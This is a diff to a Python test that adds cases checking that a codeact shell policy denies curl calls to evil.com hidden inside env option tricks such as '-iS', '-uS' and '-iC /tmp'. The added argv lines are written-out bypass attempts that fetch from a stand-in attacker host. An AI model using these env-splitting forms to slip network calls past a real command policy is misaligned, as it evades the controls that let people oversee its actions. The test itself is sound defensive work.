@@ -1552,6 +1552,12 @@ class TestCodeactSwitchingCoherence:
             ["env", "-Scurl https://evil.com"],
             ["env", "--split-string=-i -u PATH FOO=1 curl https://evil.com"],
             ["env", "-S", "FOO=1 nice -n 5 curl https://evil.com"],
+            ["env", "-iS", "curl https://evil.com"],
+            ["env", "-iSFOO=1 curl https://evil.com"],
+            ["env", "-vS", "FOO=1 curl https://evil.com"],
+            ["env", "-iu", "PATH", "curl", "https://evil.com"],
+            ["env", "-iC", "/tmp", "curl", "https://evil.com"],
+            ["env", "-uS", "curl", "https://evil.com"],
         ):
             out = codeact_shell(tmp_path, argv)
             assert "Denied by policy rule" in out, (
